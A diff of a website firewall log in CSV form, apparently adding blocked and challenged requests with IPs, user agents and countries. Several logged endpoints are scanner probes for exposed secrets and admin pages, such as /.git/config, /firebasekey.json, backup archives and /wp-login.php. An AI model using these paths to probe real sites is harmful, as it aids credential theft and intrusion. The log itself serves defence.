 2026-09-15T14:35:04.873Z,2026-09-15T12:00:14.143Z,a3b70252d9df7b21,104.197.69.115,/discord,"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/125.0.6422.60 Safari/537.36 Edge/12.246",BLOCK,US
+2026-12-01T09:11:06.661Z,2026-12-01T01:00:24.335Z,a62dd5daeac5bc82,104.197.69.115,/,"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/125.0.6422.60 Safari/537.36 Edge/12.246",BLOCK,US
 2025-12-03T10:04:11.812Z,2025-12-03T07:00:16.894Z,9a81085a0a5ab4c1,104.197.70.36,/wp-includes/js/jquery/jquery.js,"Mozilla/5.0 (Macintosh; Intel Mac OS X 10_10_1) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/39.0.2171.95 Safari/537.36",MANAGED_CHALLENGE,US
 2026-04-26T10:16:23.049Z,2026-04-26T06:00:08.227Z,9f23096ccd48f8d7,104.197.73.102,/,"Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/34.0.1847.137 Safari/4E423F",MANAGED_CHALLENGE,US
 2025-08-13T20:03:37.021Z,2025-08-13T18:00:09.439Z,96e9d00a2efcb4b8,104.197.118.83,/,Mozilla/5.0 (compatible; CMS-Checker/1.0; +https://example.com),BLOCK,US
@@ -156069,6 +156130,7 @@ Added,Date,RayID,IP,Endpoint,User-Agent,Action taken,Country
 2026-01-15T20:04:30.070Z,2026-01-15T15:00:27.213Z,9be609a9d8abfd70,104.248.146.129,/wp-admin/css/,"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/90.0.4430.85 Safari/537.36",BLOCK,SG
 2025-05-20T00:06:05.635Z,2025-05-19T20:59:21.690Z,94246aef1b10ec69,104.248.147.157,/auth/login,"Mozilla/5.0 (Windows NT 6.1; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/102.0.5005.115 Safari/537.36",CHALLENGE,SG
 2025-09-18T20:04:00.673Z,2025-09-18T14:00:23.020Z,981131de4f6f72da,104.248.148.137,/,"Mozilla/5.0 (Windows NT 11.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.0.0 Safari/537.36 Edg/126.0.0.0",MANAGED_CHALLENGE,SG
+2026-12-01T09:11:06.660Z,2026-12-01T03:00:23.862Z,a62eb1c69a0dff93,104.248.148.163,/wp-content/plugins/wps-hide-login/wps-hide-login.php,Go-http-client/1.1,BLOCK,SG
 2025-01-02T22:01:42.802Z,2025-01-02T20:20:25.632Z,8fbcec69dceefd6b,104.248.150.49,/wordpress/wp-admin/setup-config.php,Apache/2.4.34 (Ubuntu) OpenSSL/1.1.1 (internal dummy connection),MANAGED_CHALLENGE,SG
 2025-11-28T15:03:34.464Z,2025-11-28T13:00:39.568Z,9a59db0b0eebce2a,104.248.150.156,/wp-admin/css/,"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/90.0.4430.85 Safari/537.36",BLOCK,SG
 2024-11-11T14:04:40.284Z,2024-11-11T11:30:54.845Z,8e0d8c1fcd9dcdfd,104.248.151.93,/genshin-stella-mod,Mozilla/5.0 (X11; Ubuntu; Linux i686; rv:114.0) Gecko/20100101 Firefox/114.0,MANAGED_CHALLENGE,SG
@@ -164438,6 +164500,7 @@ Added,Date,RayID,IP,Endpoint,User-Agent,Action taken,Country
 2026-05-15T10:47:15.001Z,2026-05-15T06:00:29.778Z,9fbf90f7b9170961,108.49.185.36,/subscription/controller,"Mozilla/5.0 (Linux; Android 8.0; Pixel 2 Build/OPD3.170816.012) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/46.0.1254.1155 Mobile Safari/537.36",BLOCK,US
 2026-10-17T13:24:20.973Z,2026-10-17T10:10:39.520Z,a4be5f862c057d47,108.49.218.78,/booru/search,"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/145.0.0.0 Safari/537.36",MANAGED_CHALLENGE,US
 2025-12-21T15:03:45.857Z,2025-12-21T11:00:13.990Z,9b16bdf8fbe1377a,108.50.141.89,/blocklist-generator,"Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0 Safari/537.36",MANAGED_CHALLENGE,US
+2026-12-01T09:11:06.660Z,2026-11-30T15:00:26.454Z,a62a9697dcddae20,108.50.148.96,/firebasekey.json,Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36,BLOCK,US
 2026-10-03T22:36:20.857Z,2026-10-03T18:00:17.230Z,a44d954e0df6b842,108.51.65.35,/,Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36,BLOCK,US
 2026-05-18T00:36:46.438Z,2026-05-17T22:00:29.961Z,9fd54058ecdb13c3,108.51.84.99,/,"Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/148.0.0.0 Safari/537.36",MANAGED_CHALLENGE,US
 2026-01-20T15:07:49.463Z,2026-01-20T09:01:58.536Z,9c09e34d1a0850e2,108.51.170.83,/,"Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/18.0 Safari/605.1.15",MANAGED_CHALLENGE,US
@@ -169050,6 +169113,7 @@ Added,Date,RayID,IP,Endpoint,User-Agent,Action taken,Country
 2026-11-04T21:00:48.232Z,2026-11-04T13:00:06.958Z,a5532292585d0bd0,111.225.214.192,/,"Mozilla/5.0 (Windows NT 10.0; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/48.0.2564.116 Safari/537.36",BLOCK,CN
 2026-11-01T19:18:50.777Z,2026-11-01T17:00:11.973Z,a53c48f05cc8be9d,111.225.214.193,/,"Mozilla/5.0 (Windows NT 10.0; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/48.0.2564.116 Safari/537.36",BLOCK,CN
 2026-11-11T12:20:16.195Z,2026-11-11T03:00:36.065Z,a5871d73f967f5cb,111.225.214.193,/booru/feeds/tag/azki,"Mozilla/5.0 (Windows NT 10.0; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/48.0.2564.116 Safari/537.36",BLOCK,CN
+2026-12-01T09:11:06.661Z,2026-11-30T19:00:25.964Z,a62b6de73efe6612,111.225.214.193,/booru,"Mozilla/5.0 (Windows NT 10.0; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/48.0.2564.116 Safari/537.36",BLOCK,CN
 2026-07-13T20:26:13.363Z,2026-07-13T14:00:09.351Z,a1a88e8d6ecaf7ea,111.225.214.194,/,"Mozilla/5.0 (Windows NT 10.0; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/48.0.2564.116 Safari/537.36",BLOCK,CN
 2026-09-11T09:18:18.660Z,2026-09-11T06:00:12.389Z,a3944c50194edf30,111.225.214.194,/,"Mozilla/5.0 (Windows NT 10.0; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/48.0.2564.116 Safari/537.36",BLOCK,CN
 2026-10-28T20:01:16.789Z,2026-10-28T15:00:36.193Z,a51a42481861b8e4,111.225.214.194,/booru/feeds/tag/hot-spring,"Mozilla/5.0 (Windows NT 10.0; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/48.0.2564.116 Safari/537.36",BLOCK,CN
@@ -178274,6 +178338,7 @@ Added,Date,RayID,IP,Endpoint,User-Agent,Action taken,Country
 2026-08-16T00:56:14.766Z,2026-08-15T22:00:22.762Z,a2bb35ecb9e50d83,122.96.28.48,/,Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/120.0.0.0,MANAGED_CHALLENGE,CN
 2026-09-16T22:33:41.290Z,2026-09-16T18:00:19.107Z,a3c1615a09561275,122.96.28.49,/ipfs/bafkreicyqcbhpicbos7ev4mrxofwqx6hvvge7pahpta6xuspr44crai5by,Mozilla/5.077692140 Mozilla/5.0 (Windows NT 6.1; Trident/7.0; rv:11.0) like Gecko,BLOCK,CN
 2026-04-15T05:42:23.398Z,2026-04-15T02:00:45.541Z,9ec713ad0d095d5c,122.96.28.50,/,Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/120.0.0.0,MANAGED_CHALLENGE,CN
+2026-12-01T09:11:06.660Z,2026-11-30T23:00:23.898Z,a62d03420a025025,122.96.28.55,/web1.tar.gz,"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/113.0.0.0 Safari/537.36",BLOCK,CN
 2026-09-28T03:05:26.790Z,2026-09-27T22:00:04.640Z,a41d80e568efdc0d,122.96.28.59,/,Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/120.0.0.0,MANAGED_CHALLENGE,CN
 2025-07-23T05:09:00.074Z,2025-07-23T00:00:11.232Z,96364d4d08d7840c,122.96.28.60,/,Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/120.0.0.0,MANAGED_CHALLENGE,CN
 2026-04-17T00:27:05.236Z,2026-04-16T20:00:08.302Z,9ed55916fbaecba2,122.96.28.62,/,Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/120.0.0.0,MANAGED_CHALLENGE,CN
@@ -178603,6 +178668,7 @@ Added,Date,RayID,IP,Endpoint,User-Agent,Action taken,Country
 2026-11-16T23:36:46.384Z,2026-11-16T15:00:09.178Z,a5b6dbd0ce1410d6,123.6.49.18,/,"Mozilla/5.0 (Linux; U; Android 8.1.0; zh-cn; MI 8 Build/OPM1.171019.011) AppleWebKit/537.36 (KHTML, like Gecko) Version/4.0 Chrome/57.0.2987.108 Mobile Safari/537.36",BLOCK,CN
 2026-08-10T15:54:01.287Z,2026-08-10T12:00:16.197Z,a28e2cb27d3fb152,123.6.49.19,/booru/tags,"Mozilla/5.0 (Linux; Android 11; CPH2185) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/91.0.4472.101 Mobile Safari/537.36",MANAGED_CHALLENGE,CN
 2026-08-19T20:19:16.875Z,2026-08-19T16:00:20.275Z,a2d9ff749d42b6a2,123.6.49.19,/,"Mozilla/5.0 (Linux; Android 11; CPH2185) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/91.0.4472.101 Mobile Safari/537.36",MANAGED_CHALLENGE,CN
+2026-12-01T09:11:06.661Z,2026-11-30T21:00:24.657Z,a62c4d43eef024d4,123.6.49.19,/users/6abcb58a09cc177bc552892d,"Mozilla/5.0 (Linux; U; Android 8.1.0; zh-cn; MI 8 Build/OPM1.171019.011) AppleWebKit/537.36 (KHTML, like Gecko) Version/4.0 Chrome/57.0.2987.108 Mobile Safari/537.36",BLOCK,CN
 2024-10-06T02:29:12.177Z,2024-10-05T23:52:45.333Z,8cde43432ac10fc1,123.6.49.36,/,"Mozilla/5.0 (Macintosh; Intel Mac OS X 10_7_0) AppleWebKit/535.11 (KHTML, like Gecko) Chrome/17.0.963.56 Safari/535.11",CHALLENGE,CN
 2025-08-23T00:12:36.525Z,2025-08-22T22:00:21.676Z,9734f52d19ee2b92,123.6.49.36,/,"Mozilla/5.0 (Macintosh; Intel Mac OS X 10_7_0) AppleWebKit/535.11 (KHTML, like Gecko) Chrome/17.0.963.56 Safari/535.11",CHALLENGE,CN
 2026-03-25T20:10:52.406Z,2026-03-25T17:00:54.606Z,9e1f04631c14cff9,123.6.49.36,/,"Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36 Edg/120.0.0.0",MANAGED_CHALLENGE,CN
@@ -180748,6 +180814,7 @@ Added,Date,RayID,IP,Endpoint,User-Agent,Action taken,Country
 2026-08-14T01:22:22.182Z,2026-08-13T22:00:08.337Z,a2aa90da1f3208ca,124.88.113.116,/,Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/120.0.0.0,MANAGED_CHALLENGE,CN
 2026-10-06T04:22:14.968Z,2026-10-06T02:00:23.752Z,a4608faa3e1e196e,124.88.113.116,/assets/favicon-aOK6_042.ico,Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/120.0.0.0,MANAGED_CHALLENGE,CN
 2026-06-14T06:31:23.656Z,2026-06-14T04:00:26.596Z,a0b5ed2bab582b73,124.88.113.142,/Alvin9999/https/fanfan1.net/daohang/,Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/120.0.0.0,MANAGED_CHALLENGE,CN
+2026-12-01T09:11:06.660Z,2026-12-01T05:00:26.900Z,a62f34578ed5b9a4,124.88.113.158,/ipfs/bafkreicyqcbhpicbos7ev4mrxofwqx6hvvge7pahpta6xuspr44crai5by,Mozilla/4.038533357 Mozilla/4.0 (compatible; MSIE 7.0; Windows NT 5.1) QQBrowser/6.0,BLOCK,CN
 2026-08-08T05:37:51.875Z,2026-08-08T02:00:20.712Z,a27a46cffcd27db6,124.88.113.159,/assets/favicon-aOK6_042.ico,Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/120.0.0.0,MANAGED_CHALLENGE,CN
 2026-10-04T03:49:19.240Z,2026-10-03T22:00:06.375Z,a44ed2967eb02973,124.88.113.164,/,Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/120.0.0.0,MANAGED_CHALLENGE,CN
 2026-08-16T00:56:14.767Z,2026-08-15T22:00:21.186Z,a2bb4759ebc44113,124.88.113.166,/1,Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/120.0.0.0,MANAGED_CHALLENGE,CN
@@ -181468,13 +181535,17 @@ Added,Date,RayID,IP,Endpoint,User-Agent,Action taken,Country
 2026-11-25T06:33:20.047Z,2026-11-24T19:00:13.279Z,a5fa7fc86c3dae45,124.243.154.127,/documentation,curl/8.7.1,BLOCK,SG
 2026-11-19T05:31:16.720Z,2026-11-18T21:00:09.366Z,a5c988952b8c8beb,124.243.154.129,/documentation,curl/8.7.1,BLOCK,SG
 2026-11-16T23:36:46.383Z,2026-11-16T21:00:08.227Z,a5b909a18bf9fd14,124.243.154.130,/documentation/api,curl/8.7.1,BLOCK,SG
+2026-12-01T09:11:06.660Z,2026-11-30T19:00:25.573Z,a62b80e63c659f71,124.243.154.132,/,curl/8.7.1,BLOCK,SG
 2026-11-23T05:15:08.471Z,2026-11-22T19:00:02.425Z,a5ea2afa5c66fe14,124.243.154.137,/documentation,curl/8.7.1,BLOCK,SG
 2026-11-21T05:11:52.712Z,2026-11-21T01:00:14.690Z,a5db23978c996047,124.243.154.153,/,curl/8.7.1,BLOCK,SG
 2026-11-25T06:33:20.047Z,2026-11-24T19:00:14.545Z,a5fa3257697f50fc,124.243.154.153,/documentation,Mozilla/5.0,BLOCK,SG
 2026-11-19T05:31:16.721Z,2026-11-18T21:00:08.705Z,a5c9897ebcd2f8ca,124.243.154.155,/llms.txt,curl/8.7.1,BLOCK,SG
 2026-11-16T23:36:46.383Z,2026-11-16T21:00:08.574Z,a5b908c0fb51a3a6,124.243.154.156,/api,curl/8.7.1,BLOCK,SG
+2026-12-01T09:11:06.660Z,2026-11-30T19:00:24.755Z,a62b9fb5bf643aa7,124.243.154.160,/,curl/8.7.1,BLOCK,SG
 2026-11-16T23:36:46.384Z,2026-11-16T21:00:07.943Z,a5b909abaa9ca1af,124.243.154.166,/,curl/8.7.1,BLOCK,SG
+2026-12-01T09:11:06.660Z,2026-11-30T19:00:24.120Z,a62c123319765199,124.243.154.166,/,curl/8.7.1,BLOCK,SG
 2026-11-21T05:11:52.711Z,2026-11-20T21:00:03.180Z,a5da40455a5f9caa,124.243.154.167,/documentation,Mozilla/5.0,BLOCK,SG
+2026-12-01T09:11:06.660Z,2026-11-30T19:00:25.146Z,a62b9e926fcf897d,124.243.154.167,/documentation,curl/8.7.1,BLOCK,SG
 2026-11-25T06:33:20.047Z,2026-11-24T19:00:14.796Z,a5fa30a30e3cf888,124.243.154.168,/documentation,Mozilla/5.0,BLOCK,SG
 2026-11-21T05:11:52.713Z,2026-11-21T01:00:15.219Z,a5db2396f961900c,124.243.154.169,/,curl/8.7.1,BLOCK,SG
 2026-11-25T06:33:20.047Z,2026-11-24T19:00:13.569Z,a5fa71e0cd224011,124.243.154.176,/,Mozilla/5.0,BLOCK,SG
@@ -181485,7 +181556,10 @@ Added,Date,RayID,IP,Endpoint,User-Agent,Action taken,Country
 2026-11-21T05:11:52.711Z,2026-11-21T01:00:14.200Z,a5db26cddcf4f920,124.243.154.193,/,curl/8.7.1,BLOCK,SG
 2026-11-21T05:11:52.713Z,2026-11-20T21:00:03.182Z,a5da3564af846017,124.243.154.198,/documentation,curl/8.7.1,BLOCK,SG
 2026-11-19T05:31:16.721Z,2026-11-18T21:00:09.112Z,a5c9889d6bfcad9b,124.243.154.202,/documentation,curl/8.7.1,BLOCK,SG
+2026-12-01T09:11:06.660Z,2026-11-30T19:00:24.541Z,a62ba0c7dd82dfc6,124.243.154.202,/documentation,curl/8.7.1,BLOCK,SG
 2026-11-16T23:36:46.384Z,2026-11-16T21:00:08.828Z,a5b907ff8ed3a03b,124.243.154.204,/documentation,curl/8.7.1,BLOCK,SG
+2026-12-01T09:11:06.661Z,2026-11-30T21:00:24.082Z,a62c264c0df59fb5,124.243.154.213,/,Mozilla/5.0,BLOCK,SG
+2026-12-01T09:11:06.660Z,2026-11-30T19:00:25.371Z,a62b8b3c8b3af930,124.243.154.216,/documentation,curl/8.7.1,BLOCK,SG
 2026-11-21T05:11:52.713Z,2026-11-20T21:00:03.181Z,a5da383fe9459cdb,124.243.154.218,/documentation,curl/8.7.1,BLOCK,SG
 2026-09-11T09:18:18.658Z,2026-09-11T06:00:29.113Z,a3942c805a4db59a,124.243.168.106,/ip,"Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/114.0.0.0 Safari/537.36",MANAGED_CHALLENGE,SG
 2025-03-11T20:01:44.282Z,2025-03-11T18:01:27.895Z,91ec5305581e4943,124.243.169.97,/genshin-stella-mod/docs,"Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/123.0.0.0 Safari/537.36",MANAGED_CHALLENGE,SG
@@ -182363,6 +182437,7 @@ Added,Date,RayID,IP,Endpoint,User-Agent,Action taken,Country
 2026-08-29T05:12:19.300Z,2026-08-28T20:00:06.167Z,a32558a16af4cb83,129.146.72.189,/media/system/js/core.js,Go-http-client/1.1,BLOCK,US
 2026-09-04T22:00:33.112Z,2026-09-04T18:00:12.180Z,a35e95ffafb778d8,129.146.72.189,/wp-includes/css/buttons.css,Go-http-client/1.1,BLOCK,US
 2026-09-25T15:00:21.144Z,2026-09-25T10:00:23.520Z,a4092a42df2ac0ba,129.146.83.73,/media/system/js/core.js,Go-http-client/1.1,BLOCK,US
+2026-12-01T09:11:06.659Z,2026-11-30T23:00:23.905Z,a62cd4ba29f0c4e1,129.146.84.67,/wp-admin/css/,"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/90.0.4430.85 Safari/537.36",BLOCK,US
 2025-01-14T02:20:02.726Z,2025-01-14T00:25:56.498Z,901918029c8adb8e,129.146.107.184,//shop/wp-includes/wlwmanifest.xml,"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/95.0.4638.69 Safari/537.36",BLOCK,US
 2026-06-06T06:11:29.482Z,2026-06-06T00:00:09.090Z,a07284c79e5accf8,129.146.112.78,/,Scrapy/2.16.0 (+https://scrapy.org),BLOCK,US
 2024-11-21T22:01:48.615Z,2024-11-21T03:04:20.086Z,8e5d6de57983cb86,129.146.112.142,//web/wp-includes/wlwmanifest.xml,"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/95.0.4638.69 Safari/537.36",BLOCK,US
@@ -182727,6 +182802,7 @@ Added,Date,RayID,IP,Endpoint,User-Agent,Action taken,Country
 2026-10-20T14:36:31.937Z,2026-10-20T10:00:18.504Z,a4d6a511fe5cfdaa,129.226.146.146,/,"Mozilla/5.0 (iPhone; CPU iPhone OS 13_2_3 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/13.0.3 Mobile/15E148 Safari/604.1",BLOCK,SG
 2026-10-28T20:01:16.788Z,2026-10-28T15:00:09.450Z,a51a62e1ce69a8e1,129.226.146.146,/,"Mozilla/5.0 (iPhone; CPU iPhone OS 13_2_3 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/13.0.3 Mobile/15E148 Safari/604.1",BLOCK,SG
 2026-11-04T04:27:15.453Z,2026-11-03T21:00:03.790Z,a54da1baf98751fc,129.226.146.146,/documentation,"Mozilla/5.0 (iPhone; CPU iPhone OS 13_2_3 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/13.0.3 Mobile/15E148 Safari/604.1",BLOCK,SG
+2026-12-01T09:11:06.661Z,2026-12-01T05:00:27.079Z,a62f41d88dd6587f,129.226.146.146,/,"Mozilla/5.0 (iPhone; CPU iPhone OS 13_2_3 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/13.0.3 Mobile/15E148 Safari/604.1",BLOCK,SG
 2026-05-14T06:06:39.600Z,2026-05-14T02:00:26.847Z,9fb5bfc309b0ef6d,129.226.148.181,/ip,"Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/114.0.0.0 Safari/537.36",MANAGED_CHALLENGE,SG
 2025-06-17T22:10:40.136Z,2025-06-17T20:00:08.654Z,9514f8899e6b35b2,129.226.150.55,/,"Mozilla/5.0 (Windows NT 6.2; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/104.0.5112 Safari/537.36",MANAGED_CHALLENGE,SG
 2025-06-24T10:03:41.466Z,2025-06-24T06:00:30.788Z,954985e0b91b8350,129.226.150.55,/,"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/101.0.4951.67 Safari/537.36",MANAGED_CHALLENGE,SG
@@ -187647,6 +187723,7 @@ Added,Date,RayID,IP,Endpoint,User-Agent,Action taken,Country
 2026-05-25T06:30:53.377Z,2026-05-25T04:00:15.597Z,a011430d2d92b8a8,134.209.195.153,/wp-login.php,Mozilla/5.0,BLOCK,NL
 2026-11-02T22:57:46.366Z,2026-11-02T13:00:07.666Z,a54332549ca296ff,134.209.198.78,/wp-login.php,Mozilla/5.0,BLOCK,NL
 2026-08-09T10:26:51.109Z,2026-08-09T04:00:44.061Z,a28357672e789fc0,134.209.202.81,/wp-login.php,Mozilla/5.0,BLOCK,NL
+2026-12-01T09:11:06.659Z,2026-12-01T01:00:24.102Z,a62e0208ed2f1c84,134.209.206.207,/litellm/.well-known/litellm-ui-config,authorized-ai-gateway-fingerprint/1.0,BLOCK,NL
 2026-01-26T00:16:23.616Z,2026-01-25T19:00:09.921Z,9c39f6016b8b9723,134.209.206.209,/.git/config,Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/120.0.0.0 Safari/537.36,BLOCK,NL
 2026-09-04T02:29:36.620Z,2026-09-03T22:00:43.669Z,a357b621bb61151b,134.209.211.148,/,Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:84.0) Gecko/20100101 Firefox/84.0,MANAGED_CHALLENGE,US
 2025-03-17T22:01:36.753Z,2025-03-17T20:00:25.456Z,921ed1b84b9442cf,134.209.214.149,/500e642104b184d0.mkv,"Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/18.0 Safari/605.1.15",MANAGED_CHALLENGE,US
@@ -197421,6 +197498,7 @@ Added,Date,RayID,IP,Endpoint,User-Agent,Action taken,Country
 2026-10-05T11:58:59.896Z,2026-10-05T04:00:24.811Z,a45978fd9fee44bc,142.111.152.60,/wp-login.php,Mozilla/5.0,BLOCK,US
 2026-06-20T00:40:51.388Z,2026-06-19T22:00:06.386Z,a0e5655649476b53,142.111.152.72,/wp-login.php,Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/129.0.0.0 Safari/537.36,MANAGED_CHALLENGE,US
 2026-09-29T03:44:32.316Z,2026-09-29T00:00:04.461Z,a4261ee27f49f0c2,142.111.152.73,/wp-login.php,Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 Version/17.0 Safari/605.1.15,MANAGED_CHALLENGE,US
+2026-12-01T09:11:06.660Z,2026-12-01T05:00:25.821Z,a62f1accf84a2e60,142.111.152.82,/wp-login.php,Mozilla/5.0,BLOCK,US
 2026-11-03T04:56:22.996Z,2026-11-02T21:00:23.809Z,a545eccca81cddb3,142.111.152.85,/wp-login.php,Mozilla/5.0,BLOCK,US
 2026-04-29T15:38:51.965Z,2026-04-29T12:00:11.542Z,9f3dd3b3687c1284,142.111.152.86,/wp-login.php,Mozilla/5.0,BLOCK,US
 2026-06-08T16:23:08.604Z,2026-06-08T14:00:19.765Z,a0885cd16d7b4571,142.111.152.88,/wp-login.php,Mozilla/5.0 (Windows NT 10.0; Win64; rv:143.0) Gecko/20100101 Firefox/143.0,MANAGED_CHALLENGE,US
@@ -200660,6 +200738,7 @@ Added,Date,RayID,IP,Endpoint,User-Agent,Action taken,Country
 2025-03-22T04:02:08.744Z,2025-03-22T03:00:34.958Z,9241f16b08dabbd5,146.59.47.149,/genshin-stella-mod,"Mozilla/5.0 (Windows NT 10.0; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/114.0.0.0 YaBrowser/22.7.0 Yowser/2.5 Safari/537.36",MANAGED_CHALLENGE,FR
 2025-11-28T00:13:39.008Z,2025-11-27T19:00:43.728Z,9a534ee9ddb1a58e,146.59.85.61,/,"Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/113.0.0.0 Safari/537.36",MANAGED_CHALLENGE,PL
 2025-05-21T20:01:47.653Z,2025-05-21T16:01:07.347Z,9433d0be59e4026e,146.59.87.207,/,"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/42.0.2311.135 Safari/537.36 Edge/12.246",MANAGED_CHALLENGE,PL
+2026-12-01T09:11:06.660Z,2026-12-01T07:00:27.072Z,a62fb9fb085a2a51,146.59.87.207,/,"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/42.0.2311.135 Safari/537.36 Edge/12.246",BLOCK,PL
 2026-11-11T21:41:27.714Z,2026-11-11T11:00:04.056Z,a58c882b5fa9bf46,146.59.92.37,/,"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/60.0.3112.113 Safari/537.36",BLOCK,PL
 2025-09-04T05:03:25.099Z,2025-09-04T02:01:17.495Z,9799db9ceebdd476,146.59.136.90,/en/auth/login/v160,"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",BLOCK,FR
 2025-05-22T08:02:01.205Z,2025-05-22T04:00:54.955Z,94375002fe264fe6,146.59.161.7,/2019/wp-includes/wlwmanifest.xml,"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/78.0.3904.108 Safari/537.36",BLOCK,FR
@@ -208568,6 +208647,7 @@ Added,Date,RayID,IP,Endpoint,User-Agent,Action taken,Country
 2026-09-23T14:36:05.658Z,2026-09-23T08:00:42.093Z,a3f6a3544e760506,150.109.46.88,/,"Mozilla/5.0 (iPhone; CPU iPhone OS 13_2_3 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/13.0.3 Mobile/15E148 Safari/604.1",BLOCK,HK
 2026-10-03T10:09:39.883Z,2026-10-03T02:00:08.794Z,a4484fbc7b938a4c,150.109.46.88,/,"Mozilla/5.0 (iPhone; CPU iPhone OS 13_2_3 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/13.0.3 Mobile/15E148 Safari/604.1",BLOCK,HK
 2026-11-02T22:57:46.365Z,2026-11-02T13:00:14.901Z,a542b1088fbfa0e9,150.109.46.88,/,"Mozilla/5.0 (iPhone; CPU iPhone OS 13_2_3 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/13.0.3 Mobile/15E148 Safari/604.1",BLOCK,HK
+2026-12-01T09:11:06.661Z,2026-12-01T05:00:26.685Z,a62efc5faf840959,150.109.46.88,/privacy-policy,"Mozilla/5.0 (iPhone; CPU iPhone OS 13_2_3 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/13.0.3 Mobile/15E148 Safari/604.1",BLOCK,HK
 2026-10-18T02:36:58.220Z,2026-10-17T22:00:05.634Z,a4c27378b8ef850a,150.109.47.65,/booru/search,"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36",BLOCK,HK
